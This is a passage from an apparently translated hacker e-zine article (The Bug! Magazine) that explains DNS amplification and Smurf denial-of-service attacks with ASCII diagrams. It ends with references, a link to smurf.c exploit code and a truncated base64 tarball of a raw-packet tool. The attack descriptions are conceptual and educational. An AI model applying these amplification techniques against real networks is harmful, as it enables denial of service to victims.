+This attack is based on sending spoofed UDP packets with the intention of abusing recursive open DNSs, i.e. DNSs that can act as "open resolvers" and accept name resolution requests from any machine. The attack also abuses the EDNS option of the new nameservers, which is useful to the attacker because the new definitions end up generating more response traffic than the old nameservers.
+
+The scenario involving DNS amplification attacks starts with the attacker having a nameserver, preferably a compromised machine where he has access, that has a large amount of information in its response (for example TXT records, which can be 4kb, MX, among others).
+
+DNS Amplification Attack Diagram (fig. 3.3.0) [adapted from ref. 12] 
+------------------------------------------------------------------------------| 
+|                                                                             | 
+|               (1)                  ----------------           (3)           | 
+|     -----------------------------> | Nameserver 1 | --  =============       | 
+|     |                              ----------------  |            |||       | 
+| ------------                       ----------------  |            |||       | 
+| | Atacante | --------------------> | Nameserver 2 | == ====       |||       | 
+| ------------                       ----------------  |   ||        v        | 
+|        |    ------- ... ---->    ...     /           |   ||     ----------  | 
+|        |    ------- ... ---->    ...   /             |   =====> | Vitima |  | 
+|        |    ------- ... ---->    ... /               |          ----------  | 
+|        |                        ----------------     |              ^       | 
+|        -------------- ... ----> | Nameserver N | === | ============|||      | 
+|                                 ----------------     |                      | 
+|                                /  /                  |                      | 
+| ---------------------    <-----  /                   |                      | 
+| | NS (comprometido) |    <------/                    |                      | 
+| ---------------------   <----------------------------|                      | 
+|                                    (2)                                      | 
+------------------------------------------------------------------------------|
+
+NOTE: The single lines are the malicious request and the solid lines indicate the response traffic from the nameservers.
+
+
+The attacker sends specific requests to the nameservers, with the source IP as the victim's IP, asking to resolve the compromised NS.
+The numerous nameservers are not authoritative for the requested domain and comply with the request. The information about the compromised NS is cached so that if there is another request within a certain time frame the nameserver resolvers do not need to contact the compromised NS again.
+
+The nameservers send the victim a response, which is much larger than the request. Too many nameservers sending several "big" replies will saturate the victim's link.
+
+
+In short: Small requests can be amplified by relatively high factors and consume all the traffic of the attacked network.
+
+We recommend using the references to dig deeper because there is a lot more information about this attack.
+
+3.4. Smurf attacks
+
+The Smurf attack, created in mid-1998 by a hacker named TFreak, is a DoS class of amplified attacks.
+The Smurf problem is quite simple and easy to understand.
+
+Smurf takes advantage of the weakness of some networks in allowing their broadcast IPs to respond to ICMP packets.
+It is possible for an attacker to send a forged ping packet, for example, to a network broadcast with the source IP as the victim's. All computers on the network which receive the packet will then send the reply back to the host being attacked, meaning that a single packet sent by the attacker will have many replies (amplified attack).
+
+                           (fig. 3.4.0) 
+                                                       ---------- 
+                                          |----------- | Host A | 
+                                          |            ---------- 
+ ----------   <---------------------------|    ---------- 
+ | Vitima |   <------------------------------- | Host B | 
+ ---------- <-|    <-------------------------| ---------- 
+              |----------------------------- |-- 
+                                           |   |                 ---------- 
+                              Broadcast    |   |---------------  | Host D | 
+                                 ^         |    ----------       ---------- 
+             ------------        |         ---  | Host C | 
+             | Atacante |  -------              ---------- 
+             ------------
+
+Note that four is the multiplicative factor, since one "ECHO REQUEST" generated four "ECHO REPLY" packets. In a very large network of computers it is possible to amplify the attack by hundreds or thousands of times.
+
+There are several codes for performing this attack. The most famous is, without a doubt, smurf.c[@], which gave the attack its name.
+
+[@] smurf.c: http://packetstormsecurity.org/Exploit_Code_Archive/smurf.c
+
+4. End
+
+If you made it this far, congratulations! ;)
+Keep in mind that this is a basic article, and it is recommended to go to the references section to learn more about the themes discussed here.
+We hope you found this paper useful. We will be very happy with your feedback.
+
+4.1. Thanks to
+
+hash would like to thank Julio C. Fort for the determination that made it possible to release this issue of The Bug! Magazine despite all setbacks, to the rfdslabs and Gotfault people for the intellectual support and friendship. Otherwise I won't mention any names to avoid the risk of forgetting someone.
+
+I would like to thank hash, everyone at rfdslabs, gotfault.net, brunna (:@@), barrossecurity.com, BSDaemon, Filipe Balestra and risesecurity.org, Lucien Rocha and all friends around the world.
+It is also worth mentioning the Street Dogs' "Fading American Dream" CD, and several others as the soundtrack during the writing of this article.
+
+4.2 References
+
+(*) Raw Ethernet
+
+
+ARP - Q&A (http://www.geocities.com/SiliconValley/Vista/8672/network/arp.html)
+RFC 826 - An Ethernet Address Resolution Protocol (David C. Plummer) (http://www.faqs.org/rfcs/rfc826.html)
+
+Address Resolution Protocol (http://www.erg.abdn.ac.uk/users/gorry/course/inet-pages/arp.html)
+
+ARP and RARP Address Translation (http://www.comptechdoc.org/independent/networking/guide/netarp.html)
+
+ARP, Address Resolution Protocol (http://www.networksorcery.com/enp/protocol/arp.htm#Opcode)
+
+
+(*) Raw IPv4 and so on
+
+
+Unix Network Programming, Vol. 1, 3rd edition (mestre W. Richard Stevens, Bill Fener e Andrew Rudoff) [Editora Addison-Wesley | ISBN 0131411551]
+TCP/IP Illustrated, Volume 1 - The Protocols (mestre W. Richard Stevens) [Editora Addison-Wesley | ISBN 0201633469]
+
+Guia Ilustrado do TCP/IP (Matthew Naugle) [Editora Berkeley | ISBN 0471196568]
+
+Beej's Guide To Network Programming (Brian "beej" Hall) (http://www.beej.us/guide/bgnet/)
+
+Networking Part 1 e Networking Part 2 (Jesko "Rattle Snake" Huettenhain) (http://neworder.box.sk/files/ip.txt e http://neworder.box.sk/files/tcp.txt)
+
+Documentation about native raw socket programming (nitr0gen @ Exile2k) (http://packetstormsecurity.org/programming-tutorials/raw_socket.txt) -- O site original http://www.exile2k.org se encontrava offline --
+
+Raw Socket Programming (Komrade) [em italiano] (http://unsecure.altervista.org/rawsocket/rawsocket.htm)
+
+A weakness in 4.2 BSD Unix TCP/IP software (Robert T. Morris Jr.) (http://pdos.csail.mit.edu/~rtm/papers/117.pdf)
+
+RFC 1858: Security Considerations for IP Fragment Filtering (ftp://ftp.rfc-editor.org/in-notes/rfc1858.txt)
+
+DNS Amplification Attacks (Gadi Evron e Randal Vaughn) (http://www.isotf.org/news/DNS-Amplification-Attacks.pdf)
+
+TESO - Nameserver traffic amplify and NS route discovery (scut) (http://archive.cert.uni-stuttgart.de/archive/bugtraq/2000/02/msg00198.html)
+
+Anatomy of Recent DNS Reflector Attacks (Silva, Scalzo e Barber) (http://www.verisign.com/static/037903.pdf)
+
+ICMP attacks against TCP (Fernando Gont) (http://www.gont.com.ar/drafts/icmp-attacks/index.html)
+
+Project Neptune (Mike "route" Schiffman) (http://www.phrack.org/phrack/48/P48-13)
+
+The Rose Fragmentation Attack (Ken "Gandalf" Hollis) (http://digital.net/~gandalf/Rose_Frag_Attack_Explained.htm)
+
+Linux IP fragment overlap bug (Mike "route" Schiffman) (http://seclists.org/bugtraq/1997/Nov/0126.html)
+
+The LAND attack IP DoS (m3lt) (http://www.insecure.org/sploits/land.ip.DOS.html)
+
+DoS & DDoS Attacks (http://www.dos-attacks.com)
+
+Denial-of-service (aborda tambem DDoS) (http://en.wikipedia.org/wiki/Denial_of_service_attack)
+
+The Distributed Reflection DoS Attack (Steve Gibson) (http://www.grc.com/dos/drdos.htm)
+
+NOTA: Esse e' um dos poucos trabalhos serios lancados por Steve Gibson. Boa parte do que ele fala e' alarmista e infundado, devendo ser ignorado. Maiores detalhes em http://attrition.org/errata/charlatan.html#gibson
+
+5. Tarball do rrapt
+
+Below is the rrapt tarball in base64 format. Use uudecode to extract the file.
+
+--- corte aqui --- 
+
+begin-base64 644 rrapt_v2.0.tar.gz 
+H4sICO5Ms0UAA3JyYXB0X3YyLjAudGFyAO07a3faSLLzFX5FDZlJAAskYXAy 
+OM4eB+OEnTjmYrJz92ZyOEJqkMZC0uphmzz++63q1hOE4+zO7J7ZQx+DRHV1 
+
+... 
+
+1zytwvRujt4oOol4yC3LtybNXBYfp9d0IKHRRTnyWuGlEs8JEGgtMSHT7PaG 
+bU12x3nnEfufLmDfl33Zl33Zl33Zl33Zl33Zl33Zl33Zl33Zl33Zl33Zl315 
+QPl/pS46rwBQAAA= 
+==== 
+
+--- corte aqui ---
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Raw Socket Access in Windows XP
+2600 Salt Lake City
+@hacker • 7 years ago
+Famicom: Takahashi Meijin no Bōken Tō 2
+famicom carts
+@Nintendo • 5 years ago
+VCM4: Safe environments for virus management and replication
+Virus Collecting Magazine
+@eZine • 4 years ago
+WEP - analysis of vulnerabilities and attacks
+the bug magazine
+@eZine • 3 years ago
+Jun scoby and starter (green tea and raw honey)
+Mercatino
+@AniphaeS • 5 years ago
+5x06 Uncovering Translated Environments
+phearless
+@eZine • 2 years ago
+Fitting a standard USB socket to an Xbox
+xbox
+@xbox • 2 years ago
+Security Attacks to Run Your Code on the Xbox
+xbox
+@xbox • 2 years ago
+5x07 Symlink Attacks
+phearless
+@eZine • 2 years ago
+I socket con il C
+bakunin
+@eZine • 4 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 12 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 12 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 13 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 18 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
